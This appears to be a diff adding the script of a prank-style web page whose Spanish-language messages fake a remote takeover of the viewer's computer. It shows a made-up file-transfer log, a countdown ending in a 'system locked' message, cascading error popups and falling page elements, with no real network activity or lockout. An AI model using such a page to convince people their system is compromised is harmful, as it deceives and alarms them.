+                    progress += Math.floor(Math.random() * 3) + 1;
+                    const file = transferFiles[fileIdx % transferFiles.length];
+                    fileIdx++;
+
+                    if (progress >= 100) {
+                        if (downloadBar) downloadBar.style.width = '100%';
+                        if (downloadPercent) downloadPercent.textContent = '100%';
+                        if (transferLog) {
+                            transferLog.textContent += '[OK] Completado ' + batches[batchIdx % batches.length] + '\n';
+                            transferLog.scrollTop = transferLog.scrollHeight;
+                        }
+                        batchIdx++;
+                        progress = 0;
+                        if (batchIndicator) {
+                            batchIndicator.textContent = batches[batchIdx % batches.length];
+                        }
+                        if (downloadStatus) {
+                            downloadStatus.textContent = 'Iniciando ' + batches[batchIdx % batches.length] + '...';
+                        }
+                        return;
+                    }
+
+                    if (downloadBar) downloadBar.style.width = progress + '%';
+                    if (downloadPercent) downloadPercent.textContent = progress + '%';
+                    if (downloadStatus) {
+                        downloadStatus.textContent = 'Transfiriendo: ' + file;
+                    }
+                    if (transferLog) {
+                        const isMb = Math.random() < 0.35;
+                        const sizeText = isMb
+                            ? (1.1 + Math.random() * 44).toFixed(1) + ' MB'
+                            : (110 + Math.floor(Math.random() * 4200)) + ' KB';
+                        transferLog.textContent += 'OK  [' + sizeText + ']  ' + file + '\n';
+                        transferLog.scrollTop = transferLog.scrollHeight;
+                    }
+                }, 140);
+
+                // Real 5-minute countdown (300 seconds)
+                let remaining = 300;
+                function updateCountdownDisplay() {
+                    if (!lockoutTimerEl) return;
+                    const mins = String(Math.floor(remaining / 60)).padStart(2, '0');
+                    const secs = String(remaining % 60).padStart(2, '0');
+                    lockoutTimerEl.textContent = mins + ':' + secs;
+                }
+                updateCountdownDisplay();
+
+                const countdownTimer = setInterval(function () {
+                    remaining--;
+                    if (remaining <= 0) {
+                        remaining = 0;
+                        locked = true;
+                        clearInterval(countdownTimer);
+                        clearInterval(downloadTimer);
+                        updateCountdownDisplay();
+
+                        if (lockoutLabelEl) {
+                            lockoutLabelEl.textContent = 'SISTEMA BLOQUEADO - Sesión suspendida';
+                        }
+                        if (lockoutWarningEl) {
+                            lockoutWarningEl.textContent = 'Acceso local restringido por sesión remota.';
+                        }
+                        if (downloadStatus) {
+                            downloadStatus.textContent = 'SISTEMA BLOQUEADO - Sesión suspendida';
+                        }
+                        if (transferLog) {
+                            transferLog.textContent += '[LOCK] 00:00 - SISTEMA BLOQUEADO - Sesión suspendida.\n';
+                            transferLog.scrollTop = transferLog.scrollHeight;
+                        }
+                        return;
+                    }
+                    updateCountdownDisplay();
+                }, 1000);
+            }
+
+            function startPopupsCascade() {
+                if (popupsStarted) return;
+                popupsStarted = true;
+
+                const layer = document.getElementById('popups-layer');
+                if (!layer) {
+                    startFinalScreen();
+                    return;
+                }
+
+                const totalPopups = 24;
+                let spawned = 0;
+
+                const cascadeTimer = setInterval(function () {
+                    if (spawned >= totalPopups) {
+                        clearInterval(cascadeTimer);
+                        setTimeout(startFinalScreen, 1500);
+                        return;
+                    }
+
+                    if (spawned % 2 === 0) {
+                        spawnConsolePopup(layer, Math.floor(spawned / 2));
+                    } else {
+                        spawnErrorDialog(layer, spawned);
+                    }
+                    spawned++;
+                }, 150);
+            }
+
+            function startGravityDrop() {
+                const elements = Array.from(document.querySelectorAll('[data-fall="true"]'));
+                const vw = window.innerWidth;
+                const vh = window.innerHeight;
+
+                const bodies = elements.map(function (el) {
+                    const rect = el.getBoundingClientRect();
+                    const dir = Math.random() < 0.5 ? 1 : -1;
+                    return {
+                        el: el,
+                        origLeft: rect.left,
+                        origTop: rect.top,
+                        x: rect.left,
+                        y: rect.top,
+                        width: Math.max(rect.width, 8),
+                        height: Math.max(rect.height, 8),
+                        vx: (Math.random() - 0.5) * 3.0,
+                        vy: 0,
+                        angle: 0,
+                        omega: 0,
+                        dir: dir,
+                        releaseAt: Math.random() * 1400,
+                        state: 'waiting',
+                        restitution: 0.32 + Math.random() * 0.16,
+                        friction: 0.78 + Math.random() * 0.1,
+                        floorOffset: Math.random() * 20
+                    };
+                });
+
+                bodies.forEach(function (b) {
+                    b.el.style.position = 'fixed';
+                    b.el.style.left = b.origLeft + 'px';
+                    b.el.style.top = b.origTop + 'px';
+                    b.el.style.width = b.width + 'px';
+                    b.el.style.height = b.height + 'px';
+                    b.el.style.margin = '0';
+                    b.el.style.zIndex = '20';
+                    b.el.style.transformOrigin = 'center center';
+                    b.el.style.willChange = 'transform, opacity';
+                });
+
+                const startTime = performance.now();
+                let lastTime = startTime;
+                const gravity = 1500;
+
+                function step(now) {
+                    const dt = Math.min((now - lastTime) / 1000, 0.05);
+                    lastTime = now;
+                    const elapsed = now - startTime;
+
+                    if (elapsed > 3600 && !popupsStarted) {
+                        startPopupsCascade();
+                    }
+
+                    bodies.forEach(function (b) {
+                        if (b.state === 'waiting') {
+                            if (elapsed >= b.releaseAt) {
+                                b.state = 'falling';
+                                b.omega = b.dir * (70 + Math.random() * 120);
+                            }
+                        } else if (b.state === 'falling') {
+                            b.vy += gravity * dt;
+                            b.x += b.vx * 60 * dt;
+                            b.y += b.vy * dt;
+                            b.angle += b.omega * dt;
+
+                            if (b.x < 0) {
+                                b.x = 0;
+                                b.vx = Math.abs(b.vx) * 0.5;
+                                b.omega *= -0.6;
+                            } else if (b.x + b.width > vw) {
+                                b.x = vw - b.width;
+                                b.vx = -Math.abs(b.vx) * 0.5;
+                                b.omega *= -0.6;
+                            }
+
+                            const floorY = vh - b.height - b.floorOffset;
+                            if (b.y >= floorY) {
+                                b.y = floorY;
+                                if (Math.abs(b.vy) > 90) {
+                                    b.vy = -b.vy * b.restitution;
+                                    b.vx *= b.friction;
+                                    b.omega = b.omega * 0.55 + (Math.random() - 0.5) * 80;
+                                } else {
+                                    b.vy = 0;
+                                    b.vx *= 0.85;
+                                    b.omega *= 0.72;
+                                    if (Math.abs(b.vx) < 0.08 && Math.abs(b.omega) < 4) {
+                                        b.state = 'settled';
+                                    }
+                                }
+                            }
+
+                            b.el.style.transform =
+                                'translate3d(' + (b.x - b.origLeft) + 'px, ' + (b.y - b.origTop) + 'px, 0) rotate(' + b.angle + 'deg)';
+                        }
+
+                        if (elapsed > 4400) {
+                            const fade = Math.max(0, 1 - (elapsed - 4400) / 1100);
+                            b.el.style.opacity = String(fade);
+                        }
+                    });
+
+                    if (elapsed < 5600) {
+                        requestAnimationFrame(step);
+                    }
+                }
+
+                requestAnimationFrame(step);
+            }
+
+            function triggerSequence() {
+                if (started) return;
+                started = true;
+                if (autoTimer) {
+                    clearTimeout(autoTimer);
+                    autoTimer = null;
+                }
+                startGravityDrop();
+            }
+
+            document.addEventListener('DOMContentLoaded', function () {
+                const chromeUi = document.getElementById('chrome-ui') || document.body;
+                if (chromeUi) {
+                    chromeUi.addEventListener('click', triggerSequence, { once: true });
+                }
+                autoTimer = setTimeout(triggerSequence, 3000);
+            });
+        })();
+    </script>
+</body>
+</html>
